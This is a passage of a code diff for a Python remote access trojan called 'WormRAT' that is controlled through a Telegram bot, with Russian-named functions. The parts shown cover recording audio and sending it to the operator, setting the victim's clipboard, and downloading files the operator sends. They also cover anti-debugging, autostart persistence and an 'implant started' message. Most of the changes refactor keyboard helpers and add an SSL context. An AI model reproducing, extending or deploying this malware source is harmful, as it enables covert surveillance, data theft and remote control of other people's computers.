+            if 1 <= сек <= 120:
+                _записать_и_отправить(сек)
+            else:
+                tg_отправить("❌ 1-120", кб_звук())
+        except Exception:
+            tg_отправить("❌ Число", кб_звук())
+        return
     if ожидание == "clipboard_set":
         tg_отправить(установить_буфер(текст), кб_буфер())
         return
 
-    tg_отправить("❔ Не понял. /start — меню", кб_главная())
+    tg_отправить("❔ Не понял. /start — меню", rkb_главная())
 
 # ============================================================
-# ЗАГРУЗКА ФАЙЛА ОТ ПОЛЬЗОВАТЕЛЯ
+# ЗАГРУЗКА ФАЙЛА
 # ============================================================
 def обработать_документ(doc):
     if СОСТОЯНИЕ.get("ожидание") != "upload_file":
-        tg_отправить("❔ Сейчас не жду файл. Нажми «Загрузить» и укажи путь.",
-                     кб_главная())
+        tg_отправить("❔ Сейчас не жду файл. Нажми «Загрузить» и укажи путь.", rkb_главная())
         return
     file_id = doc.get("file_id")
     r = _tg_вызов("getFile", {"file_id": file_id})
@@ -1004,7 +1408,7 @@ def обработать_документ(doc):
     file_path = r["result"]["file_path"]
     url = f"https://api.telegram.org/file/bot{ТОКЕН}/{file_path}"
     try:
-        данные = urllib.request.urlopen(url, timeout=60).read()
+        данные = urllib.request.urlopen(url, timeout=60, context=_SSL_CTX).read()
     except Exception as e:
         tg_отправить(f"❌ Ошибка скачивания: {html.escape(str(e))}", кб_файлы())
         return
@@ -1017,13 +1421,7 @@ def обработать_документ(doc):
 # ============================================================
 # ОПРОС TELEGRAM
 # ============================================================
-_ПАПКА_ДАННЫХ = os.path.join(
-    os.environ.get("APPDATA") or tempfile.gettempdir(),
-    "WormRAT")
-try:
-    os.makedirs(_ПАПКА_ДАННЫХ, exist_ok=True)
-except Exception:
-    _ПАПКА_ДАННЫХ = tempfile.gettempdir()
+_ПАПКА_ДАННЫХ = _папка_данных()
 _ФАЙЛ_OFFSET = os.path.join(_ПАПКА_ДАННЫХ, "worm_offset.txt")
 
 def _загрузить_offset():
@@ -1070,8 +1468,7 @@ def цикл_опроса():
                         continue
                     текст = msg.get("text", "")
                     if текст == "/start":
-                        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:",
-                                     кб_главная())
+                        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
                     elif текст:
                         try:
                             обработать_текст(текст)
@@ -1087,7 +1484,7 @@ def цикл_опроса():
 def main():
     _анти_отладка()
     _уведомить_старт()
-    tg_отправить("🟢 <b>Имплант запущен</b>\n/start — меню", кб_главная())
+    tg_отправить("🟢 <b>Имплант запущен</b>\n/start — меню", rkb_главная())
     try:
         автозапуск()
     except Exception:
